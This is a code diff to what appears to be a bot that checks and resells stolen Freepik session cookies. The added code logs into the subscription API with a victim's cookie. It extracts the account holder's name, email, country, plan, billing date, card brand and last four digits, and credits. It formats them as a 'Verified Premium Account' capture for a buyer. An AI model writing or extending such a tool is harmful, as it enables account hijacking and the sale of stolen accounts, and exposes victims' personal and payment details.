@@ -708,13 +708,27 @@ async def process_cookie_check(checking_msg, cookie_content: str):
 async def validate_cookie_for_purchase(cookie_content: str) -> dict:
     """
     Validate a cookie before delivering to user.
-    Returns: {'valid': True/False, 'is_premium': True/False, 'credits': int, 'error': str}
+    Returns full capture details including username, email, plan, credits, country, etc.
     """
     import json
     import requests
     import asyncio
     
-    result = {'valid': False, 'is_premium': False, 'credits': 0, 'error': None}
+    result = {
+        'valid': False, 
+        'is_premium': False, 
+        'credits': 0,
+        'credits_total': 0,
+        'error': None,
+        'username': 'N/A',
+        'email': 'N/A',
+        'plan': 'N/A',
+        'country': 'N/A',
+        'status': 'N/A',
+        'next_billing': 'N/A',
+        'payment_brand': 'N/A',
+        'card_last4': 'N/A'
+    }
     
     try:
         # Parse cookies
@@ -784,6 +798,53 @@ async def validate_cookie_for_purchase(cookie_content: str) -> dict:
             result['error'] = 'Account is not premium'
             return result
         
+        # Get subscription details
+        def get_subscription():
+            return requests.get(
+                "https://www.freepik.com/user/api/my-subscriptions",
+                cookies=cookies,
+                headers=headers,
+                timeout=15
+            )
+        
+        sub_resp = await asyncio.to_thread(get_subscription)
+        
+        if sub_resp.status_code == 200:
+            try:
+                sub_data = sub_resp.json()
+                
+                # Extract billing info
+                billing = sub_data.get('billing', {})
+                result['username'] = billing.get('customerName', 'N/A')
+                result['country'] = billing.get('customerCountryCode', 'N/A')
+                result['email'] = billing.get('customerBillingEmail', 'N/A')
+                
+                # Extract payment method info
+                payment_method = sub_data.get('paymentMethod', {})
+                result['payment_brand'] = payment_method.get('brand') or payment_method.get('humanReadableTypeField', 'N/A')
+                
+                masked_number = payment_method.get('maskedNumber')
+                if masked_number:
+                    result['card_last4'] = masked_number.replace('*', '')
+                else:
+                    result['card_last4'] = payment_method.get('humanReadableValueField', 'N/A')
+                
+                # Extract purchase/subscription info
+                purchases = sub_data.get('purchases', [])
+                if purchases and len(purchases) > 0:
+                    purchase = purchases[0]
+                    result['status'] = purchase.get('purchaseStatus', 'N/A')
+                    
+                    # Get product info
+                    product = purchase.get('purchaseProduct', {})
+                    result['plan'] = product.get('productName', 'N/A')
+                    
+                    next_billing = purchase.get('purchaseNextBillingDate', '')
+                    if next_billing:
+                        result['next_billing'] = next_billing.split(' ')[0] if ' ' in next_billing else next_billing.split('T')[0]
+            except Exception as e:
+                logger.error(f"Error parsing subscription data: {e}")
+        
         # Get credits if wallet_id exists
         if wallet_id:
             try:
@@ -799,6 +860,7 @@ async def validate_cookie_for_purchase(cookie_content: str) -> dict:
                 if wallet_resp.status_code == 200:
                     wallet_data = wallet_resp.json()
                     result['credits'] = wallet_data.get('totalCreditsAvailable', 0)
+                    result['credits_total'] = wallet_data.get('totalCreditsOfPlan', 0)
             except:
                 pass
         
@@ -809,6 +871,62 @@ async def validate_cookie_for_purchase(cookie_content: str) -> dict:
         logger.error(f"Cookie validation error: {e}")
         result['error'] = str(e)[:50]
         return result
+
+
+def format_capture_message(validation: dict, stock_item: dict = None) -> str:
+    """Format full capture details for cookie delivery"""
+    country_flags = {
+        "US": "🇺🇸", "GB": "🇬🇧", "CA": "🇨🇦", "AU": "🇦🇺", "DE": "🇩🇪", "FR": "🇫🇷",
+        "ES": "🇪🇸", "IT": "🇮🇹", "BR": "🇧🇷", "MX": "🇲🇽", "IN": "🇮🇳", "JP": "🇯🇵",
+        "KR": "🇰🇷", "TR": "🇹🇷", "NL": "🇳🇱", "PL": "🇵🇱", "TH": "🇹🇭", "VN": "🇻🇳",
+        "PH": "🇵🇭", "ID": "🇮🇩", "MY": "🇲🇾", "SG": "🇸🇬", "AE": "🇦🇪", "SA": "🇸🇦"
+    }
+    
+    country_code = validation.get('country', 'N/A')
+    country_flag = country_flags.get(country_code.upper() if country_code else '', '🌍')
+    
+    username = validation.get('username', 'N/A')
+    email = validation.get('email', stock_item.get('email', 'N/A') if stock_item else 'N/A')
+    plan = validation.get('plan', stock_item.get('plan', 'N/A') if stock_item else 'N/A')
+    credits = validation.get('credits', stock_item.get('credits', 0) if stock_item else 0)
+    credits_total = validation.get('credits_total', 0)
+    status = validation.get('status', 'N/A')
+    next_billing = validation.get('next_billing', 'N/A')
+    payment_brand = validation.get('payment_brand', 'N/A')
+    card_last4 = validation.get('card_last4', '')
+    
+    # Format credits
+    if credits_total > 0:
+        credits_str = f"{credits:,}/{credits_total:,}"
+    else:
+        credits_str = f"{credits:,}"
+    
+    # Build payment info
+    payment_info = ""
+    if payment_brand and payment_brand != 'N/A':
+        if card_last4:
+            payment_info = f"💳 Payment: {payment_brand} ****{card_last4}\n"
+        else:
+            payment_info = f"💳 Payment: {payment_brand}\n"
+    
+    # Status emoji
+    status_emoji = "✅" if status.lower() == 'active' else "⚠️"
+    
+    caption = f"""🍪 *Premium Cookie File*
+
+━━━━━━━━━━━━━━━━━━━━
+{status_emoji} Status: *{status.upper()}*
+👤 User: {username}
+📧 Email: {email}
+🎯 Plan: *{plan}*
+{country_flag} Country: {country_code}
+━━━━━━━━━━━━━━━━━━━━
+💎 Credits: *{credits_str}*
+📅 Next Billing: {next_billing}
+{payment_info}━━━━━━━━━━━━━━━━━━━━
+✅ *Verified Premium Account*"""
+    
+    return caption
 
 
 async def send_cookie_check_result(checking_msg, result: dict):
